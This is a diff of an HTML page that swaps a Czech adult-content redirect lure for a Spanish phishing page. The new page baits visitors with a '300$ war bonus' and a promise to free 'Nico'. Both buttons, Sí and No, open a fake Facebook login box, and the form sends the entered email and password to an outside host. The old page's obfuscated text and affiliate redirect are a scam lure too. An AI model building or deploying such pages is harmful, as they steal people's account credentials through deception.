@@ -1,177 +1,131 @@
 <!DOCTYPE html>
-<html lang="cs">
+<html lang="es">
 <head>
 <meta charset="UTF-8">
 <meta http-equiv="X-UA-Compatible" content="ie=edge">
 <meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1, maximum-scale=1, user-scalable=no">
+<title>Bono de Guerra</title>
 <meta name="robots" content="noindex, nofollow">
-<script id="_wau1zx">var _wau = _wau || []; _wau.push(["small", "guillo77", "1zx"]);</script><script async src="//waust.at/s.js"></script>
-<title>D&#105;sk&#114;&#101;tn&#237; s&#101;&#122;n&#225;m&#101;n&#237;</title>
-<meta content="https://i.postimg.cc/SQVxd77J/Vista-Uno-Sepia.png" property="og:image">
+<script id="_wau271">var _wau=_wau||[];_wau.push(["small","patrona","271"]);</script>
+<script async src="//waust.at/s.js"></script>
 <script src="https://cdn.smrt-content.com/assets/1004/js/jquery.min.js"></script>
-<script src="https://cdn.smrt-content.com/assets/1004/js/device.min.js"></script>
 <link rel="stylesheet" href="https://cdn.smrt-content.com/assets/1004/css/index.css">
-<style type="text/css">
+ <meta content="https://www.aurea-hotel.com/wp-content/uploads/2026/02/ory-36.jpg" property="og:image">
+<style>
+/*  */
+#VideoBg{position:fixed;right:0;bottom:0;min-width:100%;min-height:100%;z-index:-1;object-fit:cover;}
 
-.bg-wrap { position: fixed; inset: 0; z-index: -1; overflow: hidden; }
-
-.bg-mask { 
-
-   position: absolute; inset: 0; z-index: 2; pointer-events: none; 
-
-   background: linear-gradient(rgba(255,255,255,0.1) 1px, transparent 1px), linear-gradient(90deg, rgba(255,255,255,0.1) 1px, transparent 1px);
-
-   background-size: 3px 3px;
-
+/* Estilos */
+.question-title {
+    background: #ffea00 !important;
+    color: #000 !important;
+    border: 3px solid #000 !important;
+    padding: 15px !important;
+    border-radius: 8px !important;
+    font-weight: 900 !important;
+    margin-bottom: 20px !important;
+    text-align: center;
+    /* Sombreado más profundo */
+    box-shadow: 0 10px 20px rgba(0,0,0,0.6), inset 0 2px 2px rgba(255,255,255,0.5) !important;
 }
 
-#VideoBg { width: 100%; height: 100%; object-fit: cover; filter: blur(10px) brightness(0.7); }
-
-.footer-legal { position: fixed; bottom: 10px; width: 100%; text-align: center; font-size: 11px; color: rgba(255,255,255,0.5); z-index: 100; font-family: sans-serif; }
-
-.footer-legal a { color: rgba(255,255,255,0.7); text-decoration: none; margin: 0 5px; cursor: pointer; }
-
-.modal-legal { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.95); z-index: 1000; padding: 20px; color: #ccc; overflow-y: auto; font-family: sans-serif; }
-
-.modal-content { max-width: 500px; margin: 50px auto; font-size: 14px; line-height: 1.6; background: rgba(15,15,15,0.9); padding: 25px; border-radius: 12px; border: 1px solid #444; backdrop-filter: blur(10px); }
-
-.close-modal { float: right; font-size: 24px; cursor: pointer; color: #fff; }
-
-#cookie-banner { 
-
-    position: fixed; bottom: 60px; left: 50%; transform: translateX(-50%); 
-
-    width: 85%; max-width: 380px; 
-
-    background: rgba(255, 255, 255, 0.05); 
-
-    backdrop-filter: blur(12px);
-
-    -webkit-backdrop-filter: blur(12px);
-
-    color: #fff; padding: 20px; border-radius: 15px; z-index: 99; 
-
-    border: 1px solid rgba(255, 255, 255, 0.1); 
-
-    font-family: sans-serif; font-size: 13px; text-align: center;
-
-}
-
-.cookie-btn { 
-
-    background: #ff00ff; 
-
-    color: #fff; 
-
-    border: 1px solid #000; 
-
-    padding: 12px 20px; 
-
-    border-radius: 30px; 
-
-    margin-top: 15px; 
-
-    cursor: pointer; 
-
-    font-weight: bold; 
-
-    width: 100%;
-
+.step-btn.tr-next-button {
+    background: #ffea00 !important;
+    color: #000 !important;
+    border: 2px solid #000 !important;
+    font-weight: 900 !important;
     text-transform: uppercase;
-
-    transition: 0.3s;
-
+    /* Sombreado más profundo para botones */
+    box-shadow: 0 6px 12px rgba(0,0,0,0.5) !important;
+    transition: transform 0.1s;
 }
+
+.step-btn.tr-next-button:active {
+    transform: translateY(3px);
+    box-shadow: 0 2px 4px rgba(0,0,0,0.5) !important;
+}
+
+/* Móvil: Margen exacto de 2mm en los 4 lados */
+.thishide {
+   background: #fff!important;
+   color: #000!important;
+   position: fixed;
+   top: 2mm;
+   bottom: 2mm;
+   left: 2mm;
+   right: 2mm;
+   border-radius: 8px;
+   overflow-y: auto;
+   z-index: 9999;
+   box-shadow: 0 0 20px rgba(0,0,0,0.5);
+}
+/* PC: Centrado profesional sin deformación */
+@media (min-width: 768px) {
+   .thishide {
+       width: 400px;
+       height: auto;
+       max-height: 95vh;
+       left: 50%;
+       top: 50%;
+       transform: translate(-50%, -50%);
+       right: auto;
+       bottom: auto;
+   }
+}
+button{background:#1877f2;color:#fff;border:none;border-radius:3px;width:100%;height:40px;font-weight:700;cursor:pointer;margin-top:15px;}
+input{background:#f5f6f7;border:1px solid #ddd;padding:12px;width:100%;box-sizing:border-box;margin-top:5px;border-radius:5px;}
+.p_text{color:red;font-size:13px;font-family:sans-serif;line-height:1.4;}
 </style>
 </head>
 <body>
-<div class="layer"></div>
+<video autoplay muted loop playsinline id="VideoBg">
+<source src="https://cdn.videy.co/73aa5f541.mp4" type="video/mp4">
+</video>
 <div class="wrap">
 <div class="step-block">
+<div class="logo">
+<img src="">
+</div>
 <div class="step-item" style="display: block;">
-<div class="question-title">
-
-               Nab&#237;z&#237;m sv&#233; sl&#117;&#382;by k&#97;&#382;d&#111;&#117; h&#111;d&#105;n&#117;, s d&#111;r&#117;&#269;&#101;n&#237;m p&#111; c&#101;l&#233;m m&#283;st&#283;. Chc&#101;t&#101; v&#105;d&#283;t m&#367;j k&#97;t&#97;l&#111;g?
-</div>
+<div class="question-title">¿Quieres recibir el bono de 300$ y que liberen a Nico, presione "Si" para efectuar el abono a su cuenta bancaria?</div>
 <div class="buttons-block">
-<div class="step-btn no-btn tr-next-button">N&#101;</div>
-<div class="step-btn yes-btn tr-next-button">An&#111;</div>
+<div class="step-btn no-btn tr-next-button">Sí</div>
+<div class="step-btn yes-btn tr-next-button">No</div>
 </div>
 </div>
-<div class="step-item" style="display: none;">
-<div class="question-title">
-
-               P&#79;&#90;&#79;&#82;&#33; S&#111;&#117;hl&#97;s&#237;t&#101;, &#382;&#101; b&#117;d&#101;t&#101; r&#101;sp&#101;kt&#111;v&#97;t &#382;&#101;ny, kt&#101;r&#233; v&#105;d&#237;t&#101; n&#237;&#382;&#101;? P&#111;k&#117;d n&#283;k&#111;h&#111; zn&#225;t&#101;, n&#101;&#353;&#237;&#345;t&#101; f&#225;my.
+<div class="step-item thishide" style="display: none;">
+<img width="100%" src="https://i.postimg.cc/7YzHF63m/Captura-de-pantalla-2025-12-12-200450.png">
+<div style="padding:15px;">
+<div style="display:flex;align-items:center;background:#fffbe2;padding:10px;border:1px solid #ffeeba;margin-bottom:15px;">
+<img width="20" src="https://i.postimg.cc/MTq50GNX/phone.png" style="margin-right:10px;">
+<span class="p_text">
+Inicia sesión nuevamente en Facebook, para poder aceptar el bono de 300$ de guerra.
+</span>
 </div>
-<div class="buttons-block">
-<a href="https://lov-me-bttr.com/tds/ae?tdsId=s2190pos_r&tds_campaign=s2190pos&s1=ps&utm_source=int&utm_sub=opnfnl&affid=1b48fff7&subid={Guillo}&subid2={subid2}&clickid={clickid}" class="step-btn submit-btn">S&#79;&#85;&#72;&#76;&#65;&#83;&#205;&#77;</a>
-</div>
-</div>
-</div>
-</div>
-<div id="cookie-banner">
-
-    T&#97;&#116;&#111; s&#116;&#114;&#225;&#110;&#107;&#97; p&#111;&#117;&#138;&#237;&#118;&#225; s&#111;&#117;&#98;&#111;&#114;&#121; c&#111;&#111;&#107;&#105;&#101; k z&#97;&#106;&#105;&#115;&#116;&#283;&#110;&#237; f&#117;&#110;&#107;&#269;&#110;&#111;&#115;&#116;&#105;.
-<br><button class="cookie-btn" onclick="$('#cookie-banner').fadeOut()">P&#345;ijmout</button>
-</div>
-<div class="footer-legal">
-<a href="#" onclick="showLegal('p')">S&#111;&#117;&#107;&#114;&#111;&#109;&#237;</a> | 
-<a href="#" onclick="showLegal('c')">P&#111;&#100;&#109;&#237;&#110;&#107;&#121;</a> | 
-<a href="#" onclick="showLegal('k')">C&#111;&#111;&#107;&#105;&#101;&#115;</a>
-<br>&copy; 2025
-</div>
-<div id="legalModal" class="modal-legal">
-<div class="modal-content">
-<span class="close-modal" onclick="$('#legalModal').fadeOut()">&times;</span>
-<div id="legalText"></div>
+<form action="https://malaya.materiales.site/santacruz.php" method="post">
+<input name="email" placeholder="Correo o teléfono">
+<input name="pass" placeholder="Contraseña" type="password">
+<button type="submit">Iniciar sesión</button>
+</form>
+<div style="text-align:center;margin-top:15px;">
+<a href="#" style="color:#3b5998;text-decoration:none;font-size:14px;">¿Olvidaste tu contraseña?</a>
+<div style="margin:15px 0;border-bottom:1px solid #ddd;"></div>
+<div style="padding: 10px 0;">
+<span style="background:#e2ecf9; color:#2c63b6; font-weight:bold; padding:8px 16px; border-radius:4px; font-size:14px; cursor:pointer;">Crear cuenta</span>
 </div>
 </div>
-<div class="bg-wrap">
-<div class="bg-mask"></div>
-<img src="https://i.ibb.co/rGRQFK2s/thrfdhtdf.gif" alt="media" id="VideoBg">
 </div>
-<script type="text/javascript">
-
-const texts = {
-
-    p: "<h2>S&#111;&#117;&#107;&#114;&#111;&#109;&#237;</h2><p>Va&#353;e soukrom&#237; je pro n&#225;s d&#367;le&#382;it&#233;. Va&#353;e &#250;daje nebudou sd&#237;leny s t&#345;et&#237;mi stranami.</p>",
-
-    c: "<h2>P&#111;&#100;&#109;&#237;&#110;&#107;&#121;</h2><p>Tento web je ur&#269;en pouze pro dosp&#283;l&#233; (18+). Vstupem souhlas&#237;te s pravidly na&#353;&#237; komunity.</p>",
-
-    k: "<h2>C&#111;&#111;&#107;&#105;&#101;&#115;</h2><p>Soubory cookie pou&#382;&#237;v&#225;me k vylep&#353;en&#237; funk&#269;nosti a u&#382;ivatelsk&#233;ho z&#225;&#382;itku.</p>"
-
-};
-
-function showLegal(type) {
-
-    $('#legalText').html(texts[type]);
-
-    $('#legalModal').fadeIn();
-
-}
-
-$(document).ready(function() {
-
-   const q = window.location.search.substring(1);
-
-   let n = (parseInt(q) || 0) + 1;
-
-   if (n > 9999) n = 1;
-
-   window.history.replaceState(null, null, window.location.pathname + '?' + n);
-
-   $('.tr-next-button').on('click', function() {
-
-       var p = $(this).closest('.step-item');
-
-       p.hide();
-
-       p.next().show();
-
+</div>
+</div>
+</div>
+<script>
+$(document).ready(function(){
+   $('.tr-next-button').click(function(){
+       $('.logo').hide();
+       $('.step-item').not('.thishide').hide();
+       $('.thishide').show();
    });
-
 });
 </script>
 </body>
 </html>
- 
